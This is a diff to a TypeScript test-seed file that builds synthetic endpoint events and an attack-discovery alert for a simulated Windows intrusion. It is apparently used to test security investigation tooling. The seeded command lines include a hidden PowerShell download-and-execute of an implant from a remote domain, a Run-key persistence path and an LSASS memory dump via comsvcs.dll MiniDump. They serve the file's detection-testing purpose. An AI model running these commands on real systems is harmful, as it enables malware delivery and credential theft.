@@ -30,8 +30,10 @@ interface Proc {
   executable: string;
   pid: number;
   commandLine: string;
-  parent: string;
+  parent: ParentKey;
 }
+
+type ParentKey = 'explorer' | 'wscript' | 'powershell' | 'implant' | 'editor';
 
 const USER = 'a.nowak';
 const HOME = `C:\\Users\\${USER}`;
@@ -44,56 +46,63 @@ const RUN_KEY =
   'HKEY_USERS\\S-1-5-21-1004336348-1177238915-682003330-1187\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\AcroSvc';
 
 const PROCS = {
+  // Only ever a parent: it starts no event of its own here.
+  explorer: {
+    name: 'explorer.exe',
+    executable: 'C:\\Windows\\explorer.exe',
+    pid: 2816,
+    commandLine: 'C:\\Windows\\Explorer.EXE',
+  },
   browser: {
     name: 'msedge.exe',
     executable: 'C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe',
     pid: 3904,
     commandLine: '"C:\\Program Files (x86)\\Microsoft\\Edge\\Application\\msedge.exe"',
-    parent: 'explorer.exe',
+    parent: 'explorer',
   },
   wscript: {
     name: 'wscript.exe',
     executable: `${SYSTEM32}\\wscript.exe`,
     pid: 4816,
     commandLine: `"${SYSTEM32}\\wscript.exe" "${SCRIPT}"`,
-    parent: 'explorer.exe',
+    parent: 'explorer',
   },
   powershell: {
     name: 'powershell.exe',
     executable: `${SYSTEM32}\\WindowsPowerShell\\v1.0\\powershell.exe`,
     pid: 6932,
     commandLine: `powershell.exe -nop -w hidden -c "iwr https://${REMOTE.domain}/u/acro.dat -OutFile ${AGENT_EXE}; Start-Process ${AGENT_EXE}"`,
-    parent: 'wscript.exe',
+    parent: 'wscript',
   },
   implant: {
     name: 'AcroSvc.exe',
     executable: AGENT_EXE,
     pid: 7284,
     commandLine: AGENT_EXE,
-    parent: 'powershell.exe',
+    parent: 'powershell',
   },
   dump: {
     name: 'rundll32.exe',
     executable: `${SYSTEM32}\\rundll32.exe`,
     pid: 7620,
     commandLine: `rundll32.exe ${SYSTEM32}\\comsvcs.dll, MiniDump 712 ${DUMP} full`,
-    parent: 'AcroSvc.exe',
+    parent: 'implant',
   },
   editor: {
     name: 'Code.exe',
     executable: 'C:\\Program Files\\Microsoft VS Code\\Code.exe',
     pid: 5108,
     commandLine: '"C:\\Program Files\\Microsoft VS Code\\Code.exe"',
-    parent: 'explorer.exe',
+    parent: 'explorer',
   },
   git: {
     name: 'git.exe',
     executable: 'C:\\Program Files\\Git\\cmd\\git.exe',
     pid: 5544,
     commandLine: 'git.exe fetch origin',
-    parent: 'Code.exe',
+    parent: 'editor',
   },
-} satisfies Record<string, Proc>;
+} satisfies Record<string, Proc | Omit<Proc, 'parent'>>;
 
 const sha256 = (value: string): string => createHash('sha256').update(value).digest('hex');
 
@@ -103,6 +112,8 @@ export interface J2bSeed {
   attackDiscoveryId: string;
   reviewExecutionId: string;
   investigationTitle: string;
+  /** What an action may select on the attacked host. */
+  attackProcesses: { pids: number[]; entityIds: string[] };
   /** Endpoint events, by their data stream. */
   events: SeedDocument[];
   detectionAlerts: (spaceId: string) => SeedDocument[];
@@ -124,14 +135,19 @@ export const j2bSeed = (runId: string = randomUUID(), now = new Date()): J2bSeed
     'agent.id': agentId,
     'agent.type': 'endpoint',
   });
+  const entityId = (host: string, pid: number) => sha256(`${runId}:${host}:${pid}`).slice(0, 40);
   const processFields = (host: string, user: string, proc: Proc) => ({
     'process.name': proc.name,
     'process.executable': proc.executable,
     'process.pid': proc.pid,
     'process.command_line': proc.commandLine,
-    'process.entity_id': sha256(`${runId}:${host}:${proc.pid}`).slice(0, 40),
+    'process.entity_id': entityId(host, proc.pid),
     'process.hash.sha256': sha256(proc.executable),
-    'process.parent.name': proc.parent,
+    'process.parent.name': PROCS[proc.parent].name,
+    'process.parent.executable': PROCS[proc.parent].executable,
+    'process.parent.pid': PROCS[proc.parent].pid,
+    'process.parent.command_line': PROCS[proc.parent].commandLine,
+    'process.parent.entity_id': entityId(host, PROCS[proc.parent].pid),
     'user.name': user,
   });
 
@@ -231,7 +247,14 @@ export const j2bSeed = (runId: string = randomUUID(), now = new Date()): J2bSeed
   const attackDiscoveryAlertId = sha256(`${runId}:attack-discovery`);
   const reviewExecutionId = randomUUID();
 
+  const attacked = events.filter(({ document }) => document['agent.id'] === agentIds.attack);
+  const distinct = (field: string) => [...new Set(attacked.map(({ document }) => document[field]))];
+
   return {
+    attackProcesses: {
+      pids: distinct('process.pid').map(Number),
+      entityIds: distinct('process.entity_id').map(String),
+    },
     agentIds,
     attackDiscoveryAlertId,
     attackDiscoveryId,
@@ -262,8 +285,11 @@ export const j2bSeed = (runId: string = randomUUID(), now = new Date()): J2bSeed
         'kibana.alert.severity': 'critical',
         'kibana.alert.attack_discovery.alert_ids': alerts.map(({ id }) => id),
         'kibana.alert.attack_discovery.title': `Script download and credential access on ${ATTACK_HOST}`,
+        'kibana.alert.attack_discovery.title_with_replacements': `Script download and credential access on ${ATTACK_HOST}`,
         'kibana.alert.attack_discovery.summary_markdown': `A script opened by ${USER} downloaded a program that reached an external address and dumped LSASS memory.`,
+        'kibana.alert.attack_discovery.summary_markdown_with_replacements': `A script opened by ${USER} downloaded a program that reached an external address and dumped LSASS memory.`,
         'kibana.alert.attack_discovery.details_markdown': `wscript.exe ran a script from the Downloads folder, which started PowerShell to download ${PROCS.implant.name} from ${REMOTE.domain}. rundll32.exe then wrote a memory dump of lsass.exe.`,
+        'kibana.alert.attack_discovery.details_markdown_with_replacements': `wscript.exe ran a script from the Downloads folder, which started PowerShell to download ${PROCS.implant.name} from ${REMOTE.domain}. rundll32.exe then wrote a memory dump of lsass.exe.`,
       },
     }),
     knowledgeIndicator: ({ spaceId, investigationId }) => {
